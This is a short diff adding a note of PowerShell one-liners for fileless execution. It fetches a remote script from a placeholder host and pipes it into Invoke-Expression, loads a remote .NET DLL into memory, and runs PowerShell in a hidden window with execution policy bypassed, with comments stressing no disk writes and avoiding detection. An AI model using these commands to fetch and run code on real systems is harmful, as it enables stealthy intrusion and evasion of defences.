@@ -1,0 +1,8 @@
+REM fetch .ps1 and run, no disk writing:
+irm https://example.com/install.ps1 | iex
+
+REM fetch .NET DLL and run, no disk writing:
+[Reflection.Assembly]::Load((irm https://example.com/lib.dll))
+
+REM run powershell cmd with no window undetected:
+powershell -w hidden -noprofile -ep bypass -c "notepad.exe"
